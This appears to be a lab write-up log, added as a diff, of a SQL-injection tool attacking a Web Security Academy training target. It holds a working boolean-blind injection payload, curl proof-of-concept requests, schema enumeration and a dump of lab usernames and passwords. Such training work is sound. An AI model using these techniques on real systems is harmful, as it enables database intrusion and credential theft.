@@ -1,0 +1,113 @@
+# Fingerprint + identity. --flush-session forces a cold run.
+$ sqlex -u https://0a2800f804156c728232e36700ed008a.web-security-academy.net/filter?category=Pets -b --flush-session --threads 8 --banner --current-user --current-db
+
+[INFO] testing 'GET' parameter 'category'
+[SUCCESS] 'category' is vulnerable
+  Backend  : Oracle
+  Technique: boolean-based blind
+  Title    : OR boolean-based blind - WHERE or HAVING clause
+  Payload  : ' OR 08197=8197-- wXyW
+  Evidence : true/false pair differentiated by Page Ratio; 5 independent arithmetic conditions reproduced the split
+
+[POC] curl -sS -k -i 'https://0a2800f804156c728232e36700ed008a.web-security-academy.net/filter?category=Pets%27%20OR%2008197%3D8197--%20wXyW'
+
+[INFO] banner: 'Oracle Database 11g Express Edition Release 11.2.0.2.0 - 64bit Production'
+[INFO] current user: 'PETER'
+[INFO] current database: 'PETER'
+
+[STATS] 735 requests in 193.7s
+
+# Schema enumeration, reusing the stored injection fingerprint.
+$ sqlex -u https://0a2800f804156c728232e36700ed008a.web-security-academy.net/filter?category=Pets -b --threads 8 -D PETER --tables
+
+[INFO] testing 'GET' parameter 'category'
+[SUCCESS] 'category' is vulnerable
+  Backend  : Oracle
+  Technique: boolean-based blind
+  Title    : OR boolean-based blind - WHERE or HAVING clause
+  Payload  : ' OR 08197=8197-- wXyW
+  Evidence : resumed from session: true/false split recorded at detection time
+
+[POC] curl -sS -k -i 'https://0a2800f804156c728232e36700ed008a.web-security-academy.net/filter?category=Pets%27%20OR%2008197%3D8197--%20wXyW'
+
+[INFO] database 'PETER' tables:
+  [1] USERS_XRVGLY
+  [2] PRODUCTS
+
+[STATS] 178 requests in 95.4s
+
+$ sqlex -u https://0a2800f804156c728232e36700ed008a.web-security-academy.net/filter?category=Pets -b --threads 8 -D PETER -T USERS_XRVGLY --columns --count
+
+[INFO] testing 'GET' parameter 'category'
+[SUCCESS] 'category' is vulnerable
+  Backend  : Oracle
+  Technique: boolean-based blind
+  Title    : OR boolean-based blind - WHERE or HAVING clause
+  Payload  : ' OR 08197=8197-- wXyW
+  Evidence : resumed from session: true/false split recorded at detection time
+
+[POC] curl -sS -k -i 'https://0a2800f804156c728232e36700ed008a.web-security-academy.net/filter?category=Pets%27%20OR%2008197%3D8197--%20wXyW'
+
+[INFO] table 'PETER.USERS_XRVGLY' columns:
+  [1] USERNAME_TPESVP
+  [2] PASSWORD_TZWTGJ
+  [3] EMAIL
+[INFO] table 'PETER.USERS_XRVGLY' has 3 entries
+
+[STATS] 307 requests in 105.6s
+
+# Dump the two credential columns, and write a report while doing it.
+$ sqlex -u https://0a2800f804156c728232e36700ed008a.web-security-academy.net/filter?category=Pets -b --threads 8 -D PETER -T USERS_XRVGLY -C USERNAME_TPESVP,PASSWORD_TZWTGJ --dump --report lab-writeup/writeups/LAB-20-report.md
+
+[INFO] testing 'GET' parameter 'category'
+[SUCCESS] 'category' is vulnerable
+  Backend  : Oracle
+  Technique: boolean-based blind
+  Title    : OR boolean-based blind - WHERE or HAVING clause
+  Payload  : ' OR 08197=8197-- wXyW
+  Evidence : resumed from session: true/false split recorded at detection time
+
+[POC] curl -sS -k -i 'https://0a2800f804156c728232e36700ed008a.web-security-academy.net/filter?category=Pets%27%20OR%2008197%3D8197--%20wXyW'
+
+[INFO] markdown report written to lab-writeup/writeups/LAB-20-report.md
+
+[INFO] dumping table 'PETER.USERS_XRVGLY' (3 rows)
+
++-----------------+----------------------+
+| USERNAME_TPESVP | PASSWORD_TZWTGJ      |
++-----------------+----------------------+
+| administrator   | iwbhmukch2yrzunp6a0t |
+| wiener          | y0zbtygdmzncpheveq75 |
+| carlos          | cpfdgw1by6z0uzqsppwh |
++-----------------+----------------------+
+[INFO] data saved to CSV under session directory
+
+[STATS] 650 requests in 147.3s
+
+# The same dump again, warm: every character comes out of the session file.
+$ sqlex -u https://0a2800f804156c728232e36700ed008a.web-security-academy.net/filter?category=Pets -b --threads 8 -D PETER -T USERS_XRVGLY -C USERNAME_TPESVP,PASSWORD_TZWTGJ --dump
+
+[INFO] testing 'GET' parameter 'category'
+[SUCCESS] 'category' is vulnerable
+  Backend  : Oracle
+  Technique: boolean-based blind
+  Title    : OR boolean-based blind - WHERE or HAVING clause
+  Payload  : ' OR 08197=8197-- wXyW
+  Evidence : resumed from session: true/false split recorded at detection time
+
+[POC] curl -sS -k -i 'https://0a2800f804156c728232e36700ed008a.web-security-academy.net/filter?category=Pets%27%20OR%2008197%3D8197--%20wXyW'
+
+
+[INFO] dumping table 'PETER.USERS_XRVGLY' (3 rows)
+
++-----------------+----------------------+
+| USERNAME_TPESVP | PASSWORD_TZWTGJ      |
++-----------------+----------------------+
+| administrator   | iwbhmukch2yrzunp6a0t |
+| wiener          | y0zbtygdmzncpheveq75 |
+| carlos          | cpfdgw1by6z0uzqsppwh |
++-----------------+----------------------+
+[INFO] data saved to CSV under session directory
+
+[STATS] 5 requests in 4.0s
+
